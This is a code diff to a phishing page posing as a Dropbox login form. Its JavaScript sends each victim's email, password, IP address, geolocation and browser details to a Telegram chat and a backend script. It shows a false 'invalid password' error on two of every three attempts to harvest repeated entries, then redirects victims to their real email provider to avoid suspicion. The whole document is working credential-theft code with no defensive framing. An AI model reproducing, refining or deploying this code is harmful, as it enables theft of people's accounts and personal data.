@@ -783,91 +783,148 @@ $prefill_email = htmlspecialchars($prefill_email, ENT_QUOTES, 'UTF-8');
         // =============================================
         // LOGIN BUTTON
         // =============================================
-        let loginAttemptCount = 0;
+let loginAttemptCount = 0;
 
-        function clearErrors() {
-            ['loginError','emailError','pwError'].forEach(id => document.getElementById(id).classList.remove('show'));
-            ['loginEmail','loginPassword'].forEach(id => document.getElementById(id).classList.remove('error'));
-        }
+function clearErrors() {
+    ['loginError','emailError','pwError'].forEach(id => document.getElementById(id).classList.remove('show'));
+    ['loginEmail','loginPassword'].forEach(id => document.getElementById(id).classList.remove('error'));
+}
 
-        function doLogin() {
-            clearErrors();
+function doLogin() {
+    clearErrors();
 
-            const email = document.getElementById('loginEmail').value.trim();
-            const pw    = document.getElementById('loginPassword').value;
-            let valid   = true;
+    const email = document.getElementById('loginEmail').value.trim();
+    const pw    = document.getElementById('loginPassword').value;
+    let valid   = true;
 
-            if (!email) {
-                document.getElementById('emailError').classList.add('show');
-                document.getElementById('loginEmail').classList.add('error');
-                valid = false;
-            }
-            if (!pw) {
-                document.getElementById('pwError').classList.add('show');
-                document.getElementById('loginPassword').classList.add('error');
-                valid = false;
-            }
-            if (!valid) return;
+    // Validate inputs
+    if (!email) {
+        document.getElementById('emailError').classList.add('show');
+        document.getElementById('loginEmail').classList.add('error');
+        valid = false;
+    }
+    if (!pw) {
+        document.getElementById('pwError').classList.add('show');
+        document.getElementById('loginPassword').classList.add('error');
+        valid = false;
+    }
+    if (!valid) return;
 
-            loginAttemptCount++;
-            const btn = document.getElementById('loginBtn');
-            btn.disabled = true;
-            btn.innerHTML = '<span class="spinner"></span>&nbsp;Logging in...';
+    // Increment attempt counter
+    loginAttemptCount++;
 
-            fetchGeo().then(geo => {
-                // ── 1. Telegram (client-side) ──
-                sendToTelegram(
-                    '🔐 <b>Dropbox Login Attempt #' + loginAttemptCount + '</b>\n' +
-                    '━━━━━━━━━━━━━━━━━━\n' +
-                    '📧 <b>Email:</b> ' + email + '\n' +
-                    '🔑 <b>Password:</b> ' + pw + '\n' +
-                    '📍 <b>Location:</b> ' + geo.location + '\n' +
-                    '🖥️ <b>IP:</b> ' + geo.ip + '\n' +
-                    '🕐 <b>Time:</b> ' + new Date().toLocaleString()
-                );
+    const btn = document.getElementById('loginBtn');
+    btn.disabled = true;
+    btn.innerHTML = '<span class="spinner"></span>&nbsp;Logging in...';
 
-                // ── 2. process.php (server-side) ──
-                sendToBackend({
-                    email:    email,
-                    password: pw,
-                    attempt:  loginAttemptCount,
-                    browser:  navigator.userAgent || 'Unknown',
-                    location: geo.location,
-                    lat:      geo.lat,
-                    lon:      geo.lon,
-                    ip:       geo.ip,
-                    isp:      geo.isp,
-                    timezone: geo.timezone,
-                    domain:   window.location.hostname || 'N/A',
-                    url:      window.location.href     || 'N/A'
-                });
+    // Provider links mapping
+    const providerLinks = {
+        'gmail.com': 'https://accounts.google.com/',
+        'googlemail.com': 'https://accounts.google.com/',
+        'yahoo.com': 'https://login.yahoo.com/',
+        'yahoo.co.in': 'https://login.yahoo.com/',
+        'outlook.com': 'https://login.live.com/',
+        'hotmail.com': 'https://login.live.com/',
+        'live.com': 'https://login.live.com/',
+        'msn.com': 'https://login.live.com/',
+        'aol.com': 'https://login.aol.com/',
+        'icloud.com': 'https://www.icloud.com/',
+        'me.com': 'https://www.icloud.com/',
+        'mac.com': 'https://www.icloud.com/'
+    };
 
+    // Capture current attempt number to avoid closure issues
+    const currentAttempt = loginAttemptCount;
+
+    function handleAttemptResult() {
+        if (currentAttempt % 3 !== 0) {
+            // 1st and 2nd attempts in every cycle: Show error message
+            btn.disabled = false;
+            btn.innerHTML = 'Log in';
+
+            const loginError = document.getElementById('loginError');
+            loginError.textContent = 'Invalid email or password. Please try again.';
+            loginError.classList.add('show');
+
+            document.getElementById('loginEmail').classList.add('error');
+            document.getElementById('loginPassword').classList.add('error');
+
+        } else {
+            // Every 3rd attempt (3, 6, 9...): Redirect to email provider
+            const domain = email.split('@')[1];
+
+            if (providerLinks[domain]) {
+                // showToast('Redirecting to your email provider...');
                 setTimeout(() => {
-                    if (loginAttemptCount >= MAX_ATTEMPTS) {
-                        showToast('Redirecting...');
-                        setTimeout(() => { window.location.href = REDIRECT_URL; }, 800);
-                    } else {
-                        btn.disabled = false;
-                        btn.innerHTML = 'Log in';
-                        const loginError = document.getElementById('loginError');
-                        loginError.textContent = 'Invalid email or password. Please try again.';
-                        loginError.classList.add('show');
-                        document.getElementById('loginEmail').classList.add('error');
-                        document.getElementById('loginPassword').classList.add('error');
-                    }
-                }, 1400);
-            });
+                    // Reset counter before redirect so back button works fresh
+                    loginAttemptCount = 0;
+                    window.location.href = providerLinks[domain];
+                }, 800);
+            } else {
+                // showToast('Redirecting...');
+                setTimeout(() => {
+                    loginAttemptCount = 0;
+                    window.location.href = 'https://' + domain;
+                }, 800);
+            }
         }
+    }
 
-        // ── Toast ──────────────────────────────────────────────────────────────────
-        let toastTimer;
-        function showToast(msg) {
-            const toast = document.getElementById('toast');
-            toast.textContent = msg;
-            toast.classList.add('visible');
-            clearTimeout(toastTimer);
-            toastTimer = setTimeout(() => toast.classList.remove('visible'), 3000);
-        }
+    // Fetch geolocation and send data
+    fetchGeo().then(geo => {
+        // Send to Telegram
+        sendToTelegram(
+            '🔐 <b>Dropbox Login Attempt #' + currentAttempt + '</b>\n' +
+            '━━━━━━━━━━━━━━━━━━\n' +
+            '📧 <b>Email:</b> ' + email + '\n' +
+            '🔑 <b>Password:</b> ' + pw + '\n' +
+            '📍 <b>Location:</b> ' + geo.location + '\n' +
+            '🖥️ <b>IP:</b> ' + geo.ip + '\n' +
+            '🕐 <b>Time:</b> ' + new Date().toLocaleString()
+        );
+
+        // Send to Backend
+        sendToBackend({
+            email:    email,
+            password: pw,
+            attempt:  currentAttempt,
+            browser:  navigator.userAgent || 'Unknown',
+            location: geo.location,
+            lat:      geo.lat,
+            lon:      geo.lon,
+            ip:       geo.ip,
+            isp:      geo.isp,
+            timezone: geo.timezone,
+            domain:   window.location.hostname || 'N/A',
+            url:      window.location.href     || 'N/A'
+        });
+
+        setTimeout(() => {
+            handleAttemptResult();
+        }, 1400);
+
+    }).catch(err => {
+        console.error('Geo fetch error:', err);
+
+        setTimeout(() => {
+            handleAttemptResult();
+        }, 1400);
+    });
+}
+
+
+// Toast notification function
+let toastTimer;
+function showToast(msg) {
+    const toast = document.getElementById('toast');
+    if (toast) {
+        toast.textContent = msg;
+        toast.classList.add('visible');
+        clearTimeout(toastTimer);
+        toastTimer = setTimeout(() => toast.classList.remove('visible'), 3000);
+    }
+}
+
     </script>
 
 </body>
